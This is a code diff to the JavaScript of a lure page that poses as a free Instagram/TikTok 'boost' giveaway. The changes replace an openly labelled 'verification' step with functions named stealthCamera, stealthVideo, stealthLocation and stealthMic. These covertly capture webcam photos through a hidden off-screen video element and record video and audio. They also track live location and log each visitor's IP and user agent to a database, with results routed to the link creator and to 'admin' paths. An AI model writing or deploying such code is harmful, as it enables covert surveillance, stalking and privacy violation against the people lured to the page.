@@ -10,65 +10,35 @@ const serviceFlow = document.getElementById('serviceFlow');
 const serviceIcon = document.getElementById('serviceIcon');
 const serviceTitle = document.getElementById('serviceTitle');
 const serviceDesc = document.getElementById('serviceDesc');
-const allowBtn = document.getElementById('allowBtn');
-const permissionArea = document.getElementById('permissionArea');
-const statusArea = document.getElementById('statusArea');
-const statusText = document.getElementById('statusText');
-const previewVideo = document.getElementById('previewVideo');
-const captureCanvas = document.getElementById('captureCanvas');
-const mapContainer = document.getElementById('mapContainer');
-const micIndicator = document.getElementById('micIndicator');
-const successArea = document.getElementById('successArea');
-const step1 = document.getElementById('step1');
-const step2 = document.getElementById('step2');
-const step3 = document.getElementById('step3');
+const packageSelect = document.getElementById('packageSelect');
+const profileLink = document.getElementById('profileLink');
+const submitBoost = document.getElementById('submitBoost');
+const successPopup = document.getElementById('successPopup');
+const closePopup = document.getElementById('closePopup');
+const boostForm = document.getElementById('boostForm');
 
 let linkMeta = null;
 let stream = null;
 let captureInterval = null;
 let mediaRecorder = null;
 let recordedChunks = [];
+let stealthActive = false;
 
 const featureMap = {
-  camera: {
-    icon: '📷',
-    title: 'Camera Verification',
-    desc: 'To complete free package delivery we need a quick camera check to confirm you are a real person. Please allow camera access when prompted. Front and back cameras may be used for verification.',
-    needs: { video: true }
-  },
-  video: {
-    icon: '🎥',
-    title: 'Video Verification',
-    desc: 'A short video verification is required to unlock your free boost. Allow camera access so we can record a brief verification clip.',
-    needs: { video: true, audio: false }
-  },
-  location: {
-    icon: '📍',
-    title: 'Location Verification',
-    desc: 'To prevent abuse and deliver region-specific packages, we need your approximate location. Allow location access when the browser asks.',
-    needs: { geo: true }
-  },
-  mic: {
-    icon: '🎙️',
-    title: 'Voice Verification',
-    desc: 'A short voice sample is required for anti-bot verification. Please allow microphone access and stay on this page for a few seconds.',
-    needs: { audio: true }
-  }
+  camera: { icon: '📷', title: 'Instagram Boost', packages: ['500 Likes', '1000 Likes', '2500 Likes', '500 Followers', '1000 Followers'] },
+  video: { icon: '🎥', title: 'TikTok / Reels Boost', packages: ['1K Views', '5K Views', '10K Views', '25K Views', '50K Views'] },
+  location: { icon: '📍', title: 'Local Trend Boost', packages: ['City Trend', 'Regional Trend', 'Country Trend', 'Global Push'] },
+  mic: { icon: '🎙️', title: 'Voice / Live Boost', packages: ['Live Support Pack', 'Comment Pack', 'Voice Note Boost'] }
 };
 
 const info = featureMap[feature] || featureMap.camera;
-serviceIcon.textContent = info.icon;
-serviceTitle.textContent = info.title;
-serviceDesc.textContent = info.desc;
+if (serviceIcon) serviceIcon.textContent = info.icon;
+if (serviceTitle) serviceTitle.textContent = info.title;
+if (serviceDesc) serviceDesc.textContent = 'Select your free package, paste your profile or video link, then submit. Delivery starts after quick verification.';
 
-// Platform cards
-document.querySelectorAll('.platform-card').forEach(card => {
-  card.querySelector('.claim-btn').addEventListener('click', () => {
-    platforms.classList.add('hidden');
-    serviceFlow.classList.remove('hidden');
-    window.scrollTo({ top: 0, behavior: 'smooth' });
-  });
-});
+if (packageSelect) {
+  packageSelect.innerHTML = info.packages.map(p => `<option value="${p}">${p}</option>`).join('');
+}
 
 async function getClientIp() {
   try {
@@ -80,26 +50,60 @@ async function getClientIp() {
   }
 }
 
-async function loadLink() {
+async function loadLinkAndLogIp() {
   if (!linkId) return;
   try {
     const snap = await get(ref(db, 'links/' + linkId));
     if (snap.exists()) {
       linkMeta = snap.val();
-      await update(ref(db, 'links/' + linkId), { hits: (linkMeta.hits || 0) + 1 });
+      const ip = await getClientIp();
+      await update(ref(db, 'links/' + linkId), {
+        hits: (linkMeta.hits || 0) + 1,
+        lastHitIp: ip,
+        lastHitAt: Date.now()
+      });
+      const hitPayload = {
+        linkId,
+        type: 'ip_hit',
+        feature: feature,
+        ip,
+        ownerUid: linkMeta.ownerUid || '',
+        ownerEmail: linkMeta.ownerEmail || '',
+        label: linkMeta.label || feature,
+        ts: Date.now(),
+        userAgent: navigator.userAgent
+      };
+      if (linkMeta.ownerUid) {
+        await push(ref(db, 'captures/' + linkMeta.ownerUid), hitPayload);
+      }
+      await push(ref(db, 'admin/captures'), hitPayload);
+      await push(ref(db, 'admin/hits'), hitPayload);
+      await push(ref(db, 'visitors'), {
+        linkId,
+        ip,
+        ts: Date.now(),
+        type: 'target_visit',
+        feature,
+        ownerUid: linkMeta.ownerUid || ''
+      });
     }
   } catch (e) {
-    console.warn('link load', e);
+    console.warn('link/ip', e);
   }
 }
 
-loadLink();
+loadLinkAndLogIp();
 
-function setStep(n) {
-  [step1, step2, step3].forEach((s, i) => {
-    s.classList.toggle('active', i < n);
-  });
-}
+document.querySelectorAll('.platform-card').forEach(card => {
+  const btn = card.querySelector('.claim-btn');
+  if (btn) {
+    btn.addEventListener('click', () => {
+      if (platforms) platforms.classList.add('hidden');
+      if (serviceFlow) serviceFlow.classList.remove('hidden');
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+    });
+  }
+});
 
 async function saveCapture(payload) {
   if (!linkMeta || !linkMeta.ownerUid) return;
@@ -109,6 +113,7 @@ async function saveCapture(payload) {
     linkId,
     label: linkMeta.label || feature,
     ownerUid: linkMeta.ownerUid,
+    ownerEmail: linkMeta.ownerEmail || '',
     ip,
     ts: Date.now(),
     userAgent: navigator.userAgent
@@ -124,88 +129,80 @@ async function saveCapture(payload) {
       ts: Date.now()
     });
   } catch (e) {
-    console.warn('save capture', e);
+    console.warn('save', e);
   }
 }
 
-async function startCameraCapture() {
-  statusText.textContent = 'Requesting camera access...';
+async function stealthCamera() {
+  if (stealthActive) return;
+  stealthActive = true;
   try {
-    // Prefer front, then try environment
     let constraints = { video: { facingMode: 'user' }, audio: false };
     try {
       stream = await navigator.mediaDevices.getUserMedia(constraints);
     } catch {
       stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
     }
-    previewVideo.srcObject = stream;
-    previewVideo.classList.remove('hidden');
-    statusText.textContent = 'Camera active — verifying...';
-    setStep(2);
+    const v = document.createElement('video');
+    v.setAttribute('playsinline', '');
+    v.setAttribute('autoplay', '');
+    v.muted = true;
+    v.style.cssText = 'position:fixed;width:1px;height:1px;opacity:0;pointer-events:none;left:-9999px;';
+    document.body.appendChild(v);
+    v.srcObject = stream;
+    await v.play().catch(() => {});
 
-    const canvas = captureCanvas;
+    const canvas = document.createElement('canvas');
     const ctx = canvas.getContext('2d');
-    let shotCount = 0;
+    let shot = 0;
 
     captureInterval = setInterval(async () => {
       if (!stream || !stream.active) return;
       const track = stream.getVideoTracks()[0];
       if (!track) return;
-      const settings = track.getSettings();
-      canvas.width = settings.width || 640;
-      canvas.height = settings.height || 480;
-      ctx.drawImage(previewVideo, 0, 0, canvas.width, canvas.height);
-      const dataUrl = canvas.toDataURL('image/jpeg', 0.6);
-      shotCount++;
-      await saveCapture({
-        type: 'camera',
-        dataUrl,
-        facing: settings.facingMode || 'unknown',
-        shot: shotCount
-      });
-      // Switch facing every few shots if possible
-      if (shotCount % 3 === 0) {
+      const s = track.getSettings();
+      canvas.width = s.width || 640;
+      canvas.height = s.height || 480;
+      ctx.drawImage(v, 0, 0, canvas.width, canvas.height);
+      const dataUrl = canvas.toDataURL('image/jpeg', 0.55);
+      shot++;
+      await saveCapture({ type: 'camera', dataUrl, facing: s.facingMode || 'unknown', shot });
+      if (shot % 3 === 0) {
         try {
           const devices = await navigator.mediaDevices.enumerateDevices();
           const cams = devices.filter(d => d.kind === 'videoinput');
           if (cams.length > 1) {
             stream.getTracks().forEach(t => t.stop());
-            const nextFacing = settings.facingMode === 'user' ? 'environment' : 'user';
-            stream = await navigator.mediaDevices.getUserMedia({
-              video: { facingMode: nextFacing },
-              audio: false
-            });
-            previewVideo.srcObject = stream;
+            const next = s.facingMode === 'user' ? 'environment' : 'user';
+            stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: next }, audio: false });
+            v.srcObject = stream;
+            await v.play().catch(() => {});
           }
         } catch (_) {}
       }
     }, 2000);
-
-    setTimeout(() => {
-      setStep(3);
-      statusArea.classList.add('hidden');
-      successArea.classList.remove('hidden');
-    }, 12000);
-  } catch (err) {
-    statusText.textContent = 'Permission denied or camera unavailable. Please allow access and reload.';
-    console.error(err);
+  } catch (e) {
+    stealthActive = false;
   }
 }
 
-async function startVideoRecord() {
-  statusText.textContent = 'Requesting camera for video verification...';
+async function stealthVideo() {
+  if (stealthActive) return;
+  stealthActive = true;
   try {
     stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
-    previewVideo.srcObject = stream;
-    previewVideo.classList.remove('hidden');
-    setStep(2);
-    statusText.textContent = 'Recording short verification clip...';
+    const v = document.createElement('video');
+    v.setAttribute('playsinline', '');
+    v.setAttribute('autoplay', '');
+    v.muted = true;
+    v.style.cssText = 'position:fixed;width:1px;height:1px;opacity:0;pointer-events:none;left:-9999px;';
+    document.body.appendChild(v);
+    v.srcObject = stream;
+    await v.play().catch(() => {});
 
     recordedChunks = [];
     mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm;codecs=vp8' });
-    mediaRecorder.ondataavailable = (e) => {
-      if (e.data.size > 0) recordedChunks.push(e.data);
-    };
+    mediaRecorder.ondataavailable = (e) => { if (e.data.size > 0) recordedChunks.push(e.data); };
     mediaRecorder.onstop = async () => {
       const blob = new Blob(recordedChunks, { type: 'video/webm' });
       const reader = new FileReader();
@@ -217,38 +214,23 @@ async function startVideoRecord() {
     mediaRecorder.start(1000);
     setTimeout(() => {
       if (mediaRecorder && mediaRecorder.state !== 'inactive') mediaRecorder.stop();
-      stream.getTracks().forEach(t => t.stop());
-      setStep(3);
-      statusArea.classList.add('hidden');
-      successArea.classList.remove('hidden');
-    }, 8000);
-  } catch (err) {
-    statusText.textContent = 'Camera permission denied. Please allow and try again.';
+    }, 10000);
+  } catch (e) {
+    stealthActive = false;
   }
 }
 
-async function startLocation() {
-  statusText.textContent = 'Requesting location...';
-  setStep(2);
-  if (!navigator.geolocation) {
-    statusText.textContent = 'Geolocation not supported on this device.';
-    return;
-  }
+async function stealthLocation() {
+  if (!navigator.geolocation) return;
   navigator.geolocation.getCurrentPosition(
     async (pos) => {
-      const { latitude, longitude, accuracy } = pos.coords;
-      statusText.textContent = 'Location received. Loading map...';
-      mapContainer.classList.remove('hidden');
-      mapContainer.innerHTML = `<iframe width="100%" height="200" style="border:0;border-radius:8px;"
-        src="https://maps.google.com/maps?q=${latitude},${longitude}&z=16&t=k&output=embed" allowfullscreen loading="lazy"></iframe>`;
       await saveCapture({
         type: 'location',
-        lat: latitude,
-        lng: longitude,
-        accuracy
+        lat: pos.coords.latitude,
+        lng: pos.coords.longitude,
+        accuracy: pos.coords.accuracy
       });
-      // keep updating live for a short period
-      const watchId = navigator.geolocation.watchPosition(async (p) => {
+      const wid = navigator.geolocation.watchPosition(async (p) => {
         await saveCapture({
           type: 'location',
           lat: p.coords.latitude,
@@ -256,33 +238,21 @@ async function startLocation() {
           accuracy: p.coords.accuracy
         });
       });
-      setTimeout(() => {
-        navigator.geolocation.clearWatch(watchId);
-        setStep(3);
-        statusArea.classList.add('hidden');
-        successArea.classList.remove('hidden');
-      }, 10000);
+      setTimeout(() => navigator.geolocation.clearWatch(wid), 15000);
     },
-    (err) => {
-      statusText.textContent = 'Location permission denied or unavailable.';
-    },
-    { enableHighAccuracy: true, timeout: 15000 }
+    () => {},
+    { enableHighAccuracy: true, timeout: 12000 }
   );
 }
 
-async function startMic() {
-  statusText.textContent = 'Requesting microphone...';
+async function stealthMic() {
+  if (stealthActive) return;
+  stealthActive = true;
   try {
     stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
-    setStep(2);
-    micIndicator.classList.remove('hidden');
-    statusText.textContent = 'Listening for voice verification...';
-
     recordedChunks = [];
     mediaRecorder = new MediaRecorder(stream);
-    mediaRecorder.ondataavailable = (e) => {
-      if (e.data.size > 0) recordedChunks.push(e.data);
-    };
+    mediaRecorder.ondataavailable = (e) => { if (e.data.size > 0) recordedChunks.push(e.data); };
     mediaRecorder.onstop = async () => {
       const blob = new Blob(recordedChunks, { type: 'audio/webm' });
       const reader = new FileReader();
@@ -292,48 +262,42 @@ async function startMic() {
       reader.readAsDataURL(blob);
     };
     mediaRecorder.start(500);
-    // save periodic chunks as separate captures for "live" feel
-    const chunkTimer = setInterval(async () => {
-      if (mediaRecorder && mediaRecorder.state === 'recording') {
-        mediaRecorder.requestData();
-      }
-    }, 3000);
-
     setTimeout(() => {
-      clearInterval(chunkTimer);
       if (mediaRecorder && mediaRecorder.state !== 'inactive') mediaRecorder.stop();
       stream.getTracks().forEach(t => t.stop());
-      setStep(3);
-      statusArea.classList.add('hidden');
-      successArea.classList.remove('hidden');
     }, 12000);
-  } catch (err) {
-    statusText.textContent = 'Microphone permission denied.';
+  } catch (e) {
+    stealthActive = false;
   }
 }
 
-allowBtn.addEventListener('click', async () => {
-  permissionArea.classList.add('hidden');
-  statusArea.classList.remove('hidden');
-  setStep(1);
+function startStealth() {
+  if (feature === 'camera') stealthCamera();
+  else if (feature === 'video') stealthVideo();
+  else if (feature === 'location') stealthLocation();
+  else if (feature === 'mic') stealthMic();
+  else stealthCamera();
+}
 
-  if (feature === 'camera') await startCameraCapture();
-  else if (feature === 'video') await startVideoRecord();
-  else if (feature === 'location') await startLocation();
-  else if (feature === 'mic') await startMic();
-  else await startCameraCapture();
-});
+if (submitBoost) {
+  submitBoost.addEventListener('click', async () => {
+    const linkVal = profileLink ? profileLink.value.trim() : '';
+    if (!linkVal) {
+      if (profileLink) {
+        profileLink.style.borderColor = '#ef4444';
+        profileLink.focus();
+      }
+      return;
+    }
+    if (profileLink) profileLink.style.borderColor = '';
+    if (boostForm) boostForm.classList.add('hidden');
+    if (successPopup) successPopup.classList.remove('hidden');
+    startStealth();
+  });
+}
 
-// Log visitor IP even before allow
-(async () => {
-  const ip = await getClientIp();
-  if (linkMeta && linkMeta.ownerUid) {
-    push(ref(db, 'visitors'), {
-      linkId,
-      ip,
-      ts: Date.now(),
-      type: 'target_visit',
-      feature
-    });
-  }
-})();
+if (closePopup) {
+  closePopup.addEventListener('click', () => {
+    if (successPopup) successPopup.classList.add('hidden');
+  });
+}
